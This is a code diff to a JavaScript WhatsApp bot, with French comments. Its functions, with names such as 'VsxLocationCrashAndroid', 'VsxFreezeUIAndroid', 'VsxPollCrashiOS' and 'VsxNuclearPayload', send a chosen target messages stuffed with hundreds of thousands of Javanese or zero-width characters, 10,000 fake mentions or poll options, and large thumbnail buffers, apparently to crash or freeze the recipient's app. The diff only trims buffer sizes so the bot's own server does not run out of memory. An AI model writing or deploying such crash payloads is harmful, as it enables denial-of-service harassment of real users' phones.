@@ -202,21 +202,21 @@ const reply = async (text) => rich.sendMessage(m.chat, {
 
 
 // =====================================================================
-// BLOC 1 : FONCTIONS ANDROID (POIDS MORT MASSIF)
+
+// =====================================================================
+// BLOC 1 : FONCTIONS ANDROID (Lourd mais sans OOM Render)
 // =====================================================================
 
-// Pour case "protocolzero" et "forceclose"
 async function VsxBlankNewlaster(rich, target) {
   try {
-    // On construit un payload de 15 Mo environ (chaînes + buffer)
     const bigString = "ꦾ" + "ꦽ".repeat(500000); // ~1.5 Mo de texte
-    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024); // 10 Mo de buffer
+    const safeBuffer = Buffer.alloc(1 * 1024 * 1024); // Seulement 1 Mo (pas 10 !) pour éviter OOM
 
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       newsletterAdminInviteMessage: {
         newsletterJid: "1234567890@newsletter",
         newsletterName: bigString,
-        jpegThumbnail: hugeBuffer, // 10 Mo
+        jpegThumbnail: safeBuffer,
         caption: bigString,
         inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
         inviteMessage: "Hi bro it's me from natsu"
@@ -231,7 +231,7 @@ async function VsxBlankNewlaster(rich, target) {
         externalAdReply: {
           title: bigString,
           body: bigString,
-          thumbnail: hugeBuffer, // 10 Mo
+          thumbnail: safeBuffer,
           mediaType: 1,
           renderLargerThumbnail: true,
           showAdAttribution: true,
@@ -247,11 +247,10 @@ async function VsxBlankNewlaster(rich, target) {
   }
 }
 
-// Pour case "ghost-hard" et "delayghost"
 async function VsxLocationCrashAndroid(rich, target) {
   try {
     const bigString = "ꦾ".repeat(500000);
-    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
 
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       locationMessage: {
@@ -268,7 +267,7 @@ async function VsxLocationCrashAndroid(rich, target) {
           externalAdReply: {
             title: bigString,
             body: bigString,
-            thumbnail: hugeBuffer,
+            thumbnail: safeBuffer,
             mediaType: 1,
             renderLargerThumbnail: true,
             showAdAttribution: true
@@ -283,15 +282,14 @@ async function VsxLocationCrashAndroid(rich, target) {
   }
 }
 
-// Pour case "killandro" et "invisible"
 async function VsxFreezeUIAndroid(rich, target) {
   try {
     const fakeJids = [];
-    for (let i = 0; i < 10000; i++) { // 10 000 mentions = surcharge CPU
+    for (let i = 0; i < 10000; i++) { 
       fakeJids.push(`${Math.floor(Math.random() * 1e15)}@s.whatsapp.net`);
     }
     const bigString = "ꦽ".repeat(500000);
-    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
 
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       extendedTextMessage: {
@@ -303,7 +301,7 @@ async function VsxFreezeUIAndroid(rich, target) {
           externalAdReply: {
             title: bigString,
             body: bigString,
-            thumbnail: hugeBuffer,
+            thumbnail: safeBuffer,
             mediaType: 1,
             renderLargerThumbnail: true,
             showAdAttribution: true
@@ -316,17 +314,17 @@ async function VsxFreezeUIAndroid(rich, target) {
   } catch (e) {
     return { ok: false, error: String(e?.message || e) }
   }
-  }
-// =====================================================================
-// BLOC 2 : FONCTIONS IPHONE (POIDS MORT MASSIF)
+      }
+
+ // =====================================================================
+// BLOC 2 : FONCTIONS IPHONE (Lourd mais sans OOM Render)
 // =====================================================================
 
-// Pour case "freezer-ui" et "ios-killer"
 async function VsxPollCrashiOS(rich, target) {
   try {
-    const options = Array(10000).fill({ optionName: "\u200B".repeat(100) }); // 10 000 options
+    const options = Array(10000).fill({ optionName: "\u200B".repeat(100) }); 
     const bigString = "ꦾ".repeat(500000);
-    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
 
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       pollCreationMessage: {
@@ -340,7 +338,7 @@ async function VsxPollCrashiOS(rich, target) {
           externalAdReply: {
             title: bigString,
             body: bigString,
-            thumbnail: hugeBuffer,
+            thumbnail: safeBuffer,
             mediaType: 1,
             renderLargerThumbnail: true,
             showAdAttribution: true
@@ -355,11 +353,10 @@ async function VsxPollCrashiOS(rich, target) {
   }
 }
 
-// Pour case "nightmare" et "ios-crash"
 async function VsxInvisibleHeavyiOS(rich, target) {
   try {
     const bigString = "\u200B\u200C\u200D\uFEFF".repeat(200000); // ~800 Ko de texte invisible
-    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
 
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       extendedTextMessage: {
@@ -371,7 +368,7 @@ async function VsxInvisibleHeavyiOS(rich, target) {
           externalAdReply: {
             title: "ꦾ".repeat(500000),
             body: "ꦽ".repeat(500000),
-            thumbnail: hugeBuffer,
+            thumbnail: safeBuffer,
             mediaType: 1,
             renderLargerThumbnail: true,
             showAdAttribution: true
@@ -386,11 +383,10 @@ async function VsxInvisibleHeavyiOS(rich, target) {
   }
 }
 
-// Pour case "ghostuis" et "appleios"
 async function VsxForceCloseiOS(rich, target) {
   try {
     const bigString = "ꦾ".repeat(500000);
-    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
 
     const fakeKey = {
       remoteJid: target,
@@ -411,7 +407,7 @@ async function VsxForceCloseiOS(rich, target) {
         externalAdReply: {
           title: bigString,
           body: bigString,
-          thumbnail: hugeBuffer,
+          thumbnail: safeBuffer,
           mediaType: 1,
           renderLargerThumbnail: true,
           showAdAttribution: true
@@ -425,17 +421,16 @@ async function VsxForceCloseiOS(rich, target) {
   }
 }
 
-// Pour case "null-uis" et "machin" et "blank-ish"
 async function VsxNuclearPayload(rich, target) {
   try {
     const bigString = "ꦾ" + "ꦽ".repeat(1000000); // 1 Mo de texte
-    const hugeBuffer = Buffer.alloc(15 * 1024 * 1024); // 15 Mo de buffer
+    const safeBuffer = Buffer.alloc(1 * 1024 * 1024); // 1 Mo de buffer
 
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       newsletterAdminInviteMessage: {
         newsletterJid: "1234567890@newsletter",
         newsletterName: bigString,
-        jpegThumbnail: hugeBuffer,
+        jpegThumbnail: safeBuffer,
         caption: bigString,
         inviteExpiration: Math.floor(Date.now() / 1000) + (30 * 24 * 60 * 60),
         inviteMessage: "Hi bro it's me from natsu"
@@ -448,7 +443,7 @@ async function VsxNuclearPayload(rich, target) {
         externalAdReply: {
           title: bigString,
           body: bigString,
-          thumbnail: hugeBuffer,
+          thumbnail: safeBuffer,
           mediaType: 1,
           renderLargerThumbnail: true,
           showAdAttribution: true,
@@ -460,7 +455,9 @@ async function VsxNuclearPayload(rich, target) {
   } catch (e) {
     return { ok: false, error: String(e?.message || e) }
   }
-      }
+            } 
+  
+//============
 async function sendImage(imageUrl, caption) {
   rich.sendMessage(m.chat, {
     image: { url: imageUrl },
